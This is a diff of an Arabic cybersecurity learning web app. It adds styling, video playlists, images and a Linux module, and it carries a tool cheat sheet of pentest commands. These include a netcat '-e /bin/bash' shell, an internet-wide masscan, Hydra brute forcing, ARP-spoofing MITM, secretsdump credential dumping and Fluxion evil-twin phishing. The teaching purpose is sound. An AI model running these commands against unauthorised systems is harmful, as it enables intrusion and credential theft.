@@ -306,6 +306,9 @@ textarea{display:block;width:100%;resize:none;height:64px;min-height:64px;max-he
 .say.playing{background:color-mix(in srgb,var(--u,#17b890) 22%,transparent)}
 h1 .say::after,h2 .say::after,h3 .say::after,.nl .say::after{display:none}
 .sayhint{background:var(--sf);border-radius:12px;padding:8px 12px;font-size:14px;color:var(--mut);margin:8px 0}
+.pyc,.pyo{direction:ltr;text-align:left;white-space:pre-wrap;border-radius:14px;padding:12px 14px;font:13px/1.6 "JetBrains Mono",ui-monospace,monospace;overflow-x:auto}.pyc{background:#13212b;color:#e6f1ff;border-inline-start:5px solid #4c8dff}.pyo{background:#0b1416;color:#9ff5d2;margin-top:-6px}.pyo::before{content:"الناتج";display:block;font:700 11px "Readex Pro",sans-serif;color:#6fae9a;text-align:right;direction:rtl}
+.cmp td>span[dir=ltr]{display:inline-block;text-align:left}
+.shx{background:#0b1416;color:#d7f7ec;direction:ltr;text-align:left;border-radius:14px;padding:12px 14px;white-space:pre-wrap;font:13px/1.65 "JetBrains Mono",ui-monospace,monospace;overflow-x:auto}.shx .pp{color:#3ee6b0;font-weight:700}.shx b{color:#fff}
 .warnbox{background:#fff4e6;border-inline-start:5px solid #ff8a3d;border-radius:12px;padding:10px 12px;margin:12px 0;line-height:1.7}
 .tipbx{background:#e8f6ff;border-inline-start:5px solid #4c8dff;border-radius:12px;padding:10px 12px;margin:12px 0;line-height:1.7}
 </style>
@@ -316,7 +319,7 @@ h1 .say::after,h2 .say::after,h3 .say::after,.nl .say::after{display:none}
 <nav class="tabs"><a href="#home" data-k="home"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M3 11 12 3l9 8v9a1 1 0 0 1-1 1h-5v-6H9v6H4a1 1 0 0 1-1-1Z" fill="currentColor"/></svg>التعلم</a><a href="#review" data-k="review"><svg viewBox="0 0 24 24" aria-hidden="true"><rect x="3" y="5" width="14" height="16" rx="3" fill="currentColor" opacity=".45"/><rect x="7" y="3" width="14" height="16" rx="3" fill="currentColor"/></svg>المراجعة</a><a href="#play" data-k="play"><svg viewBox="0 0 24 24" aria-hidden="true"><rect x="2" y="4" width="20" height="16" rx="3" fill="currentColor" opacity=".45"/><path d="m6 9 3 3-3 3M11 15h6" stroke="currentColor" stroke-width="2.4" fill="none" stroke-linecap="round" stroke-linejoin="round"/></svg>التدريب</a><a href="#me" data-k="me"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="m12 2 3 6.5 7 .8-5.2 4.8 1.5 7-6.3-3.6L5.7 21l1.5-7L2 9.3l7-.8Z" fill="currentColor"/></svg>إنجازاتي</a></nav>
 <div id="toast" role="status" aria-live="polite"></div>
 <script>
-const APPVER='2.0';
+const APPVER='2.1';
 const TOOLS=[{"name": "Nmap", "desc": "أداة فحص المنافذ والخدمات الأقوى والأكثر استخداماً في العالم.", "cmds": ["nmap -sV <target>", "nmap -A <target>", "nmap -sC <target>", "nmap -p- <target>", "nmap --script vuln <target>"], "url": "https://nmap.org/"}, {"name": "Masscan", "desc": "أسرع أداة لفحص المنافذ على نطاق واسع.", "cmds": ["masscan -p1-65535 <target> --rate=1000", "masscan -p80,443 0.0.0.0/0 --rate=10000"], "url": "https://github.com/robertdavidgraham/masscan"}, {"name": "Netcat", "desc": "سكين الجيش السويسري للشبكات - نقل البيانات والاتصالات.", "cmds": ["nc -lvnp 4444", "nc <target> 80", "nc -e /bin/bash <target> 4444"], "url": "https://nc110.sourceforge.io/"}, {"name": "Metasploit Framework", "desc": "أشهر إطار عمل لاختبار الاختراق واستغلال الثغرات.", "cmds": ["msfconsole", "use exploit/...", "set RHOSTS <target>", "exploit"], "url": "https://www.metasploit.com/"}, {"name": "Responder", "desc": "أداة لالتقاط كلمات المرور عبر بروتوكولات LLMNR, NBT-NS, MDNS.", "cmds": ["responder -I eth0", "responder -I eth0 -wrf"], "url": "https://github.com/lgandx/Responder"}, {"name": "Impacket", "desc": "مجموعة أدوات Python للتعامل مع بروتوكولات الشبكة.", "cmds": ["psexec.py user:pass@<target>", "secretsdump.py user:pass@<target>", "smbclient.py user:pass@<target>"], "url": "https://github.com/SecureAuthCorp/impacket"}, {"name": "CrackMapExec", "desc": "أداة قوية لاختبار اختراق Active Directory والشبكات.", "cmds": ["crackmapexec smb <target> -u user -p pass", "crackmapexec smb <target> --shares", "crackmapexec smb <target> --sam"], "url": "https://github.com/byt3bl33d3r/CrackMapExec"}, {"name": "Enum4linux", "desc": "أداة لجمع المعلومات من أنظمة Windows عبر SMB.", "cmds": ["enum4linux -a <target>", "enum4linux -U <target>", "enum4linux -S <target>"], "url": "https://github.com/CiscoCXSecurity/enum4linux"}, {"name": "Burp Suite", "desc": "أشهر Suite لاختبار اختراق الويب - Proxy, Scanner, Intruder.", "cmds": ["Proxy: اعتراض وتعديل الطلبات", "Repeater: إعادة إرسال الطلبات", "Intruder: هجمات التخمين والحقن", "Scanner: فحص الثغرات التلقائي"], "url": "https://portswigger.net/burp"}, {"name": "OWASP ZAP", "desc": "أداة مفتوحة المصدر لاختبار أمان تطبيقات الويب.", "cmds": ["zap.sh -daemon -port 8080", "Active Scan للفحص التلقائي", "Spider لاكتشاف الروابط"], "url": "https://www.zaproxy.org/"}, {"name": "SQLmap", "desc": "أداة آلية لاكتشاف واستغلال ثغرات SQL Injection.", "cmds": ["sqlmap -u \"http://target.com?id=1\"", "sqlmap -u URL --dbs", "sqlmap -u URL -D dbname --tables", "sqlmap -u URL --dump"], "url": "https://sqlmap.org/"}, {"name": "Gobuster", "desc": "أداة سريعة لاكتشاف المسارات والملفات المخفية.", "cmds": ["gobuster dir -u URL -w wordlist.txt", "gobuster dns -d domain.com -w wordlist.txt", "gobuster vhost -u URL -w wordlist.txt"], "url": "https://github.com/OJ/gobuster"}, {"name": "Dirsearch", "desc": "أداة Python لاكتشاف المسارات والملفات.", "cmds": ["dirsearch -u https://target.com -e php,html", "dirsearch -u URL -w wordlist.txt", "dirsearch -u URL --recursive"], "url": "https://github.com/maurosoria/dirsearch"}, {"name": "Nikto", "desc": "ماسح ثغرات الويب الكلاسيكي.", "cmds": ["nikto -h https://target.com", "nikto -h URL -p 8080", "nikto -h URL -ssl"], "url": "https://cirt.net/Nikto2"}, {"name": "WFuzz", "desc": "أداة مرنة للـ Fuzzing واختبار الويب.", "cmds": ["wfuzz -c -w wordlist.txt URL/FUZZ", "wfuzz -c -z file,wordlist.txt -d \"user=FUZZ\" URL"], "url": "https://wfuzz.readthedocs.io/"}, {"name": "FFuf", "desc": "أداة Fuzzing سريعة جداً مكتوبة بـ Go.", "cmds": ["ffuf -u URL/FUZZ -w wordlist.txt", "ffuf -u URL -H \"Host: FUZZ.target.com\" -w wordlist.txt"], "url": "https://github.com/ffuf/ffuf"}, {"name": "Nuclei", "desc": "ماسح ثغرات سريع وقابل للتخصيص بالقوالب.", "cmds": ["nuclei -u https://target.com", "nuclei -l urls.txt -t cves/", "nuclei -u URL -severity critical,high"], "url": "https://nuclei.projectdiscovery.io/"}, {"name": "XSSStrike", "desc": "أداة متقدمة لاكتشاف ثغرات XSS.", "cmds": ["python xsstrike.py -u \"URL?param=value\"", "python xsstrike.py -u URL --crawl"], "url": "https://github.com/s0md3v/XSStrike"}, {"name": "Wireshark", "desc": "أداة قوية لتحليل حزم البيانات والتقاطها.", "cmds": ["http.request (فلتر HTTP)", "tcp.flags.syn==1 (اتصالات جديدة)", "ip.addr == 192.168.1.1", "dns (فلتر DNS)", "tcp.port == 80"], "url": "https://www.wireshark.org/"}, {"name": "Tcpdump", "desc": "أداة سطر أوامر لالتقاط حزم الشبكة.", "cmds": ["tcpdump -i eth0", "tcpdump -i eth0 port 80", "tcpdump -i eth0 host 192.168.1.1", "tcpdump -w capture.pcap", "tcpdump -r capture.pcap"], "url": "https://www.tcpdump.org/"}, {"name": "Tshark", "desc": "نسخة سطر الأوامر من Wireshark.", "cmds": ["tshark -i eth0", "tshark -r file.pcap", "tshark -i eth0 -f \"port 80\"", "tshark -Y \"http.request\""], "url": "https://www.wireshark.org/docs/man-pages/tshark.html"}, {"name": "NetworkMiner", "desc": "أداة تحليل جنائي للشبكات واستخراج الملفات.", "cmds": ["تحليل ملفات PCAP", "استخراج الصور والملفات", "اكتشاف أنظمة التشغيل", "تتبع الجلسات"], "url": "https://www.netresec.com/index.ashx?page=NetworkMiner"}, {"name": "Ettercap", "desc": "أداة لهجمات Man-in-the-Middle وتحليل الشبكة.", "cmds": ["ettercap -T -q -i eth0", "ettercap -G (واجهة رسومية)", "ettercap -T -M arp:remote /target1/ /target2/"], "url": "https://www.ettercap-project.org/"}, {"name": "Bettercap", "desc": "أداة حديثة للهجمات على الشبكة والمراقبة.", "cmds": ["bettercap -iface eth0", "net.probe on", "net.sniff on", "arp.spoof on"], "url": "https://www.bettercap.org/"}, {"name": "Shodan", "desc": "محرك بحث للأجهزة المتصلة بالإنترنت.", "cmds": ["shodan search \"apache\"", "shodan host 1.1.1.1", "port:22 country:SA", "org:\"company name\""], "url": "https://www.shodan.io/"}, {"name": "Censys", "desc": "منصة بحث عن الأجهزة والشهادات.", "cmds": ["services.port: 443", "location.country: \"Saudi Arabia\"", "services.software.product: \"nginx\""], "url": "https://censys.io/"}, {"name": "Amass", "desc": "أداة قوية لاكتشاف النطاقات الفرعية.", "cmds": ["amass enum -d target.com", "amass enum -passive -d target.com", "amass intel -whois -d target.com"], "url": "https://github.com/owasp-amass/amass"}, {"name": "Subfinder", "desc": "أداة سريعة لاكتشاف النطاقات الفرعية.", "cmds": ["subfinder -d target.com", "subfinder -d target.com -o output.txt", "subfinder -dL domains.txt"], "url": "https://github.com/projectdiscovery/subfinder"}, {"name": "theHarvester", "desc": "أداة لجمع البريد الإلكتروني والنطاقات.", "cmds": ["theHarvester -d target.com -b google", "theHarvester -d target.com -b all", "theHarvester -d target.com -l 500"], "url": "https://github.com/laramies/theHarvester"}, {"name": "DNSRecon", "desc": "أداة لجمع معلومات DNS.", "cmds": ["dnsrecon -d target.com", "dnsrecon -d target.com -t axfr", "dnsrecon -d target.com -D wordlist.txt -t brt"], "url": "https://github.com/darkoperator/dnsrecon"}, {"name": "Fierce", "desc": "أداة لاكتشاف DNS والنطاقات.", "cmds": ["fierce --domain target.com", "fierce --domain target.com --subdomains"], "url": "https://github.com/mschwager/fierce"}, {"name": "Recon-ng", "desc": "إطار عمل كامل للاستطلاع.", "cmds": ["recon-ng", "workspaces create target", "modules load recon/domains-hosts/hackertarget", "run"], "url": "https://github.com/lanmaster53/recon-ng"}, {"name": "Ghidra", "desc": "أداة هندسة عكسية مجانية من NSA.", "cmds": ["تحليل الملفات التنفيذية", "Decompiler قوي", "دعم معماريات متعددة", "سكربتات Python/Java"], "url": "https://ghidra-sre.org/"}, {"name": "IDA Pro / IDA Free", "desc": "المعيار الذهبي في الهندسة العكسية.", "cmds": ["Disassembler متقدم", "تحليل الرسم البياني", "سكربتات Python (IDAPython)", "دعم الإضافات"], "url": "https://hex-rays.com/ida-free/"}, {"name": "Radare2", "desc": "إطار عمل مفتوح المصدر للهندسة العكسية.", "cmds": ["r2 binary_file", "aaa (تحليل كامل)", "pdf (طباعة الدالة)", "V (الوضع المرئي)"], "url": "https://rada.re/"}, {"name": "Binary Ninja", "desc": "منصة تحليل ثنائي حديثة.", "cmds": ["واجهة مستخدم حديثة", "تحليل آلي متقدم", "سكربتات Python", "دعم الإضافات"], "url": "https://binary.ninja/"}, {"name": "x64dbg", "desc": "مصحح أخطاء مفتوح المصدر لـ Windows.", "cmds": ["تصحيح أخطاء x86/x64", "تحليل ديناميكي", "نقاط توقف متقدمة", "تتبع البرامج"], "url": "https://x64dbg.com/"}, {"name": "OllyDbg", "desc": "مصحح أخطاء كلاسيكي لبرامج Windows 32-bit.", "cmds": ["تصحيح أخطاء x86", "تحليل الكود", "تعديل الذاكرة", "تتبع الاستدعاءات"], "url": "http://www.ollydbg.de/"}, {"name": "Autopsy", "desc": "منصة تحقيق جنائي رقمي شاملة.", "cmds": ["تحليل الأقراص الصلبة", "استرجاع الملفات المحذوفة", "تحليل التايم لاين", "استخراج البيانات الوصفية"], "url": "https://www.autopsy.com/"}, {"name": "Volatility", "desc": "أداة تحليل ذاكرة RAM.", "cmds": ["vol.py -f memdump.raw imageinfo", "vol.py -f memdump.raw --profile=Win10x64 pslist", "vol.py -f memdump.raw --profile=Win10x64 netscan", "vol.py -f memdump.raw --profile=Win10x64 filescan"], "url": "https://www.volatilityfoundation.org/"}, {"name": "FTK Imager", "desc": "أداة إنشاء صور جنائية للأقراص.", "cmds": ["إنشاء صور E01/DD", "استعراض الأدلة", "تصدير الملفات", "حساب الـ Hash"], "url": "https://www.exterro.com/ftk-imager"}, {"name": "Sleuth Kit", "desc": "مجموعة أدوات تحليل جنائي للأنظمة.", "cmds": ["mmls disk.img", "fls -r -o 2048 disk.img", "icat -o 2048 disk.img 12345", "tsk_recover -o 2048 disk.img output/"], "url": "https://www.sleuthkit.org/"}, {"name": "Foremost", "desc": "أداة استرجاع الملفات بناءً على التوقيعات.", "cmds": ["foremost -i disk.img", "foremost -t jpg,png -i disk.img", "foremost -i disk.img -o output/"], "url": "http://foremost.sourceforge.net/"}, {"name": "Plaso / Log2Timeline", "desc": "أداة إنشاء تايم لاين من مصادر متعددة.", "cmds": ["log2timeline.py timeline.plaso disk.img", "psort.py -o l2tcsv timeline.plaso", "pinfo.py timeline.plaso"], "url": "https://plaso.readthedocs.io/"}, {"name": "Maltego", "desc": "أداة تحليل العلاقات والروابط بين البيانات.", "cmds": ["تحليل الشبكات الاجتماعية", "ربط البيانات تلقائياً", "استخراج العلاقات", "تصور البيانات"], "url": "https://www.maltego.com/"}, {"name": "SpiderFoot", "desc": "أداة OSINT آلية شاملة.", "cmds": ["spiderfoot -l 127.0.0.1:5001", "فحص تلقائي للنطاقات", "جمع معلومات من 100+ مصدر", "تقارير مفصلة"], "url": "https://www.spiderfoot.net/"}, {"name": "Sherlock", "desc": "البحث عن أسماء المستخدمين عبر المنصات.", "cmds": ["sherlock username", "sherlock user1 user2 user3", "sherlock -o results.txt username"], "url": "https://github.com/sherlock-project/sherlock"}, {"name": "Holehe", "desc": "التحقق من البريد الإلكتروني عبر المنصات.", "cmds": ["holehe email@example.com", "التحقق من 120+ موقع", "اكتشاف الحسابات المرتبطة"], "url": "https://github.com/megadose/holehe"}, {"name": "GHunt", "desc": "أداة OSINT لحسابات Google.", "cmds": ["ghunt email email@gmail.com", "ghunt doc URL", "استخراج معلومات من Gmail"], "url": "https://github.com/mxrch/GHunt"}, {"name": "ExifTool", "desc": "استخراج البيانات الوصفية من الملفات.", "cmds": ["exiftool image.jpg", "exiftool -gps:all image.jpg", "exiftool -all= image.jpg"], "url": "https://exiftool.org/"}, {"name": "Creepy", "desc": "تتبع المواقع الجغرافية من الصور.", "cmds": ["تحليل الصور", "استخراج إحداثيات GPS", "عرض على الخريطة"], "url": "https://www.geocreepy.com/"}, {"name": "FOCA", "desc": "استخراج البيانات الوصفية من المستندات.", "cmds": ["تحليل PDF, DOC, XLS", "اكتشاف المستخدمين", "معلومات الخوادم", "البيانات المخفية"], "url": "https://github.com/ElevenPaths/FOCA"}, {"name": "Aircrack-ng", "desc": "مجموعة أدوات كاملة لاختبار أمان الشبكات اللاسلكية.", "cmds": ["airmon-ng start wlan0", "airodump-ng wlan0mon", "airodump-ng -c 6 --bssid XX:XX:XX:XX:XX:XX -w capture wlan0mon", "aircrack-ng -w wordlist.txt capture.cap"], "url": "https://www.aircrack-ng.org/"}, {"name": "Wifite", "desc": "أداة آلية لاختراق شبكات WiFi.", "cmds": ["wifite", "wifite --wpa --dict wordlist.txt", "wifite -e \"network_name\""], "url": "https://github.com/derv82/wifite2"}, {"name": "Reaver", "desc": "أداة لاستغلال ثغرات WPS.", "cmds": ["reaver -i wlan0mon -b XX:XX:XX:XX:XX:XX", "reaver -i wlan0mon -b XX:XX:XX:XX:XX:XX -vv"], "url": "https://github.com/t6x/reaver-wps-fork-t6x"}, {"name": "Kismet", "desc": "نظام كشف الشبكات اللاسلكية والتنصت.", "cmds": ["kismet", "كشف الشبكات المخفية", "تحليل حركة الشبكة", "دعم GPS"], "url": "https://www.kismetwireless.net/"}, {"name": "Fern WiFi Cracker", "desc": "أداة رسومية لاختراق شبكات WiFi.", "cmds": ["واجهة رسومية سهلة", "هجمات WEP/WPA/WPS", "هجمات MITM"], "url": "https://github.com/savio-code/fern-wifi-cracker"}, {"name": "Fluxion", "desc": "أداة هجمات Evil Twin والتصيد.", "cmds": ["هجوم Evil Twin", "التصيد للحصول على كلمة المرور", "واجهة تفاعلية"], "url": "https://github.com/FluxionNetwork/fluxion"}, {"name": "Hydra", "desc": "أداة تخمين كلمات المرور عبر البروتوكولات المختلفة.", "cmds": ["hydra -l admin -P passwords.txt ssh://target", "hydra -L users.txt -P pass.txt ftp://target", "hydra -l admin -P pass.txt http-post-form \"...\"", "hydra -l user -P pass.txt rdp://target"], "url": "https://github.com/vanhauser-thc/thc-hydra"}, {"name": "John the Ripper", "desc": "أداة كسر كلمات المرور الشهيرة.", "cmds": ["john --wordlist=rockyou.txt hashes.txt", "john --format=NT hashes.txt", "john --show hashes.txt", "unshadow passwd shadow > combined.txt"], "url": "https://www.openwall.com/john/"}, {"name": "Hashcat", "desc": "أسرع أداة لكسر الـ Hashes باستخدام GPU.", "cmds": ["hashcat -m 0 hashes.txt wordlist.txt", "hashcat -m 1000 hashes.txt wordlist.txt", "hashcat -m 0 -a 3 hashes.txt ?a?a?a?a", "hashcat --show hashes.txt"], "url": "https://hashcat.net/hashcat/"}, {"name": "Medusa", "desc": "أداة تخمين كلمات المرور بالتوازي.", "cmds": ["medusa -h target -u admin -P pass.txt -M ssh", "medusa -H hosts.txt -U users.txt -P pass.txt -M ftp"], "url": "http://foofus.net/goons/jmk/medusa/medusa.html"}, {"name": "CeWL", "desc": "أداة إنشاء قوائم كلمات من المواقع.", "cmds": ["cewl -d 2 -m 5 https://target.com", "cewl -d 2 -m 5 -w wordlist.txt https://target.com", "cewl -e -a https://target.com"], "url": "https://github.com/digininja/CeWL"}, {"name": "Crunch", "desc": "أداة إنشاء قوائم كلمات مخصصة.", "cmds": ["crunch 8 8 -o wordlist.txt", "crunch 6 8 abc123 -o wordlist.txt", "crunch 8 8 -t pass@@@@"], "url": "https://github.com/jim3ma/crunch"}, {"name": "Nessus", "desc": "أشهر ماسح ثغرات تجاري في العالم.", "cmds": ["فحص شامل للشبكة", "تقارير احترافية", "تحديثات مستمرة للثغرات", "دعم الامتثال"], "url": "https://www.tenable.com/products/nessus"}, {"name": "OpenVAS", "desc": "ماسح ثغرات مفتوح المصدر قوي.", "cmds": ["gvm-setup", "gvm-start", "فحص شامل للشبكات", "تقارير مفصلة"], "url": "https://www.openvas.org/"}, {"name": "Nexpose", "desc": "ماسح ثغرات من Rapid7.", "cmds": ["فحص الشبكة", "تحليل المخاطر", "تكامل مع Metasploit", "تقارير الامتثال"], "url": "https://www.rapid7.com/products/nexpose/"}, {"name": "Qualys", "desc": "منصة سحابية لإدارة الثغرات.", "cmds": ["فحص الأصول", "إدارة الثغرات", "الامتثال المستمر", "تقارير تفصيلية"], "url": "https://www.qualys.com/"}, {"name": "Lynis", "desc": "أداة تدقيق أمان لأنظمة Linux/Unix.", "cmds": ["lynis audit system", "lynis show details", "lynis show suggestions"], "url": "https://cisofy.com/lynis/"}, {"name": "Trivy", "desc": "ماسح ثغرات للـ Containers والـ IaC.", "cmds": ["trivy image nginx:latest", "trivy fs .", "trivy config .", "trivy repo https://github.com/..."], "url": "https://trivy.dev/"}];
 // ===== رسومات المواضيع (أيقونات خطية 24×24) =====
 const TPATH={
@@ -1768,7 +1771,7 @@ const figs=(...a)=>`<div class="figs">${a.map(x=>fig(x[0],x[1])).join('')}<\/div
 const flow=(a,hot)=>`<div class="flow">${a.map((x,i)=>`<span class="${i===hot?'hot':''}">${x}<\/span>`).join('<i>←<\/i>')}<\/div>`;
 const steps=a=>`<ol class="steps">${a.map(x=>`<li>${x}<\/li>`).join('')}<\/ol>`;
 const cycle=a=>`<div class="cycle">${a.map(x=>`<span>${x}<\/span>`).join('')}<\/div>`;
-const cmp=(h,rows)=>`<table class="cmp"><thead><tr>${h.map(x=>`<th>${x}<\/th>`).join('')}<\/tr><\/thead><tbody>${rows.map(r=>`<tr>${r.map(c=>`<td>${c}<\/td>`).join('')}<\/tr>`).join('')}<\/tbody><\/table>`;
+const cmp=(h,rows)=>`<table class="cmp"><thead><tr>${h.map(x=>`<th>${x}<\/th>`).join('')}<\/tr><\/thead><tbody>${rows.map(r=>`<tr>${r.map(c=>`<td>${/^[\x20-\x7E]+$/.test(c)&&c[0]!=="<"?`<span dir="ltr">${c}<\/span>`:c}<\/td>`).join('')}<\/tr>`).join('')}<\/tbody><\/table>`;
 const pyr=(a,cols)=>`<div class="pyr">${a.map((x,i)=>`<div style="width:${35+i*(65/(a.length-1||1))}%;background:${cols[i%cols.length]}">${x}<\/div>`).join('')}<\/div>`;
 const warn=x=>`<div class="warnbox">⚠️ ${x}<\/div>`,tip=x=>`<div class="tipbx">💡 ${x}<\/div>`,note=x=>`<div class="note">${x}<\/div>`;
 const dg=(svg,cap)=>`<div class="dg">${svg}${cap?`<div class="cap">${cap}<\/div>`:''}<\/div>`;
@@ -2389,6 +2392,1138 @@ bank:[
 {t:'ord',q:'رتّب حساب الخسارة السنوية المتوقعة:',o:['حدد قيمة الأصل AV','قدّر عامل التعرض EF','احسب SLE = AV × EF','قدّر ARO','احسب ALE = SLE × ARO'],e:'ثم قارن ALE بتكلفة الضابط.'}
 ]}
 );
+// ================= v2.1: لينكس بالتفصيل =================
+YTV.linux={l:'PLDRMxi70CdSD48OPJbsDZRt4l0GvWJ2iG',v:['ZVAddIMB3mg','kDeDYgJerUA','h1wdllWAVCs','fTo6g_kRGF0','B1FRT8HlmTo','iQkrjSytwSA','I1n6n5FiT6o','TN9J8QO-gS4','OtgzOM2bWfc','m9ZRuM26FMg','ckWxLLJuQ5w','nv2pCzHPJBM','w-foEe55qWA','5Jkse1Htp08','7EfdIte4oA8','REX8xRfdtAs','OwlSECMFKMc','1b4iQEbn-Do','7zMlKzATHIA','tYfE2LL4Ws8','RI3cjup9Td0','vB2ihHqyRaA']};
+YTV.pycyber={l:'PLQecpJ5wKrfsF7mZVJxvy53I7FimkGxzZ',v:['KMOS1aPgpgo','GCZKorC_a7s','V1wmohBt0AE','oIfT_3dURRg','3uDOe9bahW8','qh28rY11930','DU8XH5GBfqc','uyqBKADzzrA','Ca5_V7YgUo0','J8hwHQDlQGc','YTtRw8AGLRI','NS0dGzpDPSk','J-lu1WeM478','PjgUNOiXwK0']};
+YTV.netplus={l:'PLH-n8YK76vIiuIZoWvHL7AvtrDV7hR3He',v:['RFK4Kc_aJYg','8cAmDg65qyk','02Jo7gR9GnA','U5ETRBzGzQk','UV_T_744vRo','jhpN6Uh7uEQ','ziHWjVhb-6A','pb2hhd1fhAs','IbqAVzYWKes','GxtyySPBeaY','ju58R4f4JBY','lBn-9D_MqJU','WeXFpleuRlc','E3IbLs9hxiw','qKS4ZfKENew','Ah64EqEIZ9Y','3w-mKSm3XbE','ZayMyB_iJT8','O2-HFicmk54','K7qMOYFSzsY','aWfWS_WZvzQ','8UIGUjvg6nQ','8-mpgi203V0','D_PoyqT9DAc','bR8OlNmnn54','mdEM1FFRPng','4dHtrA5rluU','jPxCHWFbDy8','Za4wGdwWHOA','cdsHAUW6TZ8','dUh9gHyiIJ0','ww9Hykspj0E','QeFb5e-saeU','DpO6DrLM3as','_4YzjTwHPI4']};
+YTV.chuck={l:'PLIhvC56v63IJVXv0GJcl9vO5Z6znCVb1P',v:['S7MNX_UD7vY','9eH16Fxeb9o','p9ScLm9S3B4','CRdL1PcherM','3kfO61Mensg','oIRkXulqJA4','wwwAXlE4OtU','6-66D9J5PkY','xPi4uZu4uF0','80vIin4xGp8','37tyxaQbtN4','y8h5qY3zwic','MLxgmkRzgIQ','E3DEJ7odWq0','0W4JZIWtjLQ','5WfiTHiU4x8','tcae4TSSMo8','8bhvn9tQk8o','2-i5x8KCfII','oZGZRtaGyG8','mJ_5qeqGOaI','B1vqKQIPxr0','6zopTcQFhqM','OD2vG5st4zI']};
+Object.assign(IMG,{
+tux:[WT+'3/35/Tux.svg/960px-Tux.svg.png','Tux.svg'],
+htop:[WT+'6/60/Htop_3.0.1_screenshot.png/960px-Htop_3.0.1_screenshot.png','Htop_3.0.1_screenshot.png'],
+bash:[WT+'8/82/Gnu-bash-logo.svg/960px-Gnu-bash-logo.svg.png','Gnu-bash-logo.svg'],
+kali:[WT+'4/4b/Kali_Linux_2.0_wordmark.svg/960px-Kali_Linux_2.0_wordmark.svg.png','Kali_Linux_2.0_wordmark.svg'],
+ubuntu:[WT+'7/76/Ubuntu-logo-2022.svg/960px-Ubuntu-logo-2022.svg.png','Ubuntu-logo-2022.svg'],
+vim:[WT+'9/9f/Vimlogo.svg/960px-Vimlogo.svg.png','Vimlogo.svg'],
+rpi:[WT+'7/73/Raspberry_Pi_1%2C_Pi_5%2C_Pi_400%2C_Pico_and_Zero_2_%28cropped%29.jpg/960px-Raspberry_Pi_1%2C_Pi_5%2C_Pi_400%2C_Pico_and_Zero_2_%28cropped%29.jpg','Raspberry_Pi_1,_Pi_5,_Pi_400,_Pico_and_Zero_2_(cropped).jpg'],
+linus:[WT+'0/01/LinuxCon_Europe_Linus_Torvalds_03_%28cropped%29.jpg/960px-LinuxCon_Europe_Linus_Torvalds_03_%28cropped%29.jpg','LinuxCon_Europe_Linus_Torvalds_03_(cropped).jpg'],
+cabletest:[WT+'7/76/Cable-tester-and-analyzer-0c.jpg/960px-Cable-tester-and-analyzer-0c.jpg','Cable-tester-and-analyzer-0c.jpg'],
+cat6:[WT+'6/61/EthernetCableGreen.jpg/960px-EthernetCableGreen.jpg','EthernetCableGreen.jpg'],
+coax:[WU+'7/73/RG-59.jpg','RG-59.jpg'],
+rj:[WU+'7/7f/Rjxx.jpg','Rjxx.jpg'],
+fiber:[WU+'4/49/Fibreoptic.jpg','Fibreoptic.jpg'],
+fiberc:[WU+'3/3b/MMF_optical.jpg','MMF_optical.jpg'],
+hub:[WU+'d/d9/4_port_netgear_ethernet_hub.jpg','4_port_netgear_ethernet_hub.jpg'],
+patch:[WT+'2/2a/Patchpanel2.JPG/960px-Patchpanel2.JPG','Patchpanel2.JPG'],
+poe:[WT+'f/f1/ZyXEL_ZyAIR_G-1000_and_D-Link_DWL-P50_20060829_2.jpg/960px-ZyXEL_ZyAIR_G-1000_and_D-Link_DWL-P50_20060829_2.jpg','ZyXEL_ZyAIR_G-1000_and_D-Link_DWL-P50_20060829_2.jpg'],
+ap:[WT+'f/f9/Cisco_Aironet_1131AG_-_Close.jpg/960px-Cisco_Aironet_1131AG_-_Close.jpg','Cisco_Aironet_1131AG_-_Close.jpg'],
+router:[WT+'8/85/ASR9006.jpg/960px-ASR9006.jpg','ASR9006.jpg'],
+sfp:[WT+'8/83/SFP_board_2.jpg/960px-SFP_board_2.jpg','SFP_board_2.jpg'],
+wshark:[WT+'c/cf/Wireshark_3.6_screenshot.png/960px-Wireshark_3.6_screenshot.png','Wireshark_3.6_screenshot.png'],
+imap:[WT+'d/d2/Internet_map_1024.jpg/960px-Internet_map_1024.jpg','Internet_map_1024.jpg'],
+subcable:[WT+'1/11/Submarine_cable_cross-section_3D_plain.svg/960px-Submarine_cable_cross-section_3D_plain.svg.png','Submarine_cable_cross-section_3D_plain.svg'],
+srvroom:[WT+'2/26/Datove_centrum_TCP.jpg/960px-Datove_centrum_TCP.jpg','Datove_centrum_TCP.jpg'],
+rack:[WT+'2/28/Rackunit.svg/960px-Rackunit.svg.png','Rackunit.svg'],
+ipv6h:[WT+'4/4c/IPv6_header-en.svg/960px-IPv6_header-en.svg.png','IPv6_header-en.svg'],
+modem:[WU+'e/e5/Analogue_modem_-_acoustic_coupler.jpg','Analogue_modem_-_acoustic_coupler.jpg'],
+wifi:[WT+'a/ae/WiFi_Logo.svg/960px-WiFi_Logo.svg.png','WiFi_Logo.svg'],
+pylogo:[WT+'c/c3/Python-logo-notext.svg/960px-Python-logo-notext.svg.png','Python-logo-notext.svg'],
+vscode:[WT+'9/9a/Visual_Studio_Code_1.35_icon.svg/960px-Visual_Studio_Code_1.35_icon.svg.png','Visual_Studio_Code_1.35_icon.svg'],
+jupyter:[WT+'3/38/Jupyter_logo.svg/960px-Jupyter_logo.svg.png','Jupyter_logo.svg'],
+punch:[WT+'7/7c/2punchCards-square.jpg/960px-2punchCards-square.jpg','2punchCards-square.jpg'],
+eniac:[WT+'5/56/ENIAC_at_Moore_School_of_Electrical_Engineering_%282026-09-21%29.webp/960px-ENIAC_at_Moore_School_of_Electrical_Engineering_%282026-09-21%29.webp.png','ENIAC_at_Moore_School_of_Electrical_Engineering_(2026-09-21).webp']
+});
+// طرفية وهمية للعرض: [[أمر، مخرجات]]
+const sh=(rows,user)=>`<pre class="shx">${rows.map(([c,o])=>`<span class="pp">${user||'kali@kali'}:~$<\/span> <b>${esc2(c)}<\/b>${o?'\n'+esc2(o):''}`).join('\n')}<\/pre>`;
+function esc2(s){return String(s).replace(/[&<>]/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;'})[c])}
+
+const SVG_FHS=`<svg viewBox="0 0 360 200" font-family="JetBrains Mono,monospace" font-size="11" text-anchor="middle">
+<rect x="160" y="6" width="40" height="26" rx="8" fill="#17b890"/><text x="180" y="24" fill="#fff" font-weight="700">/<\/text>
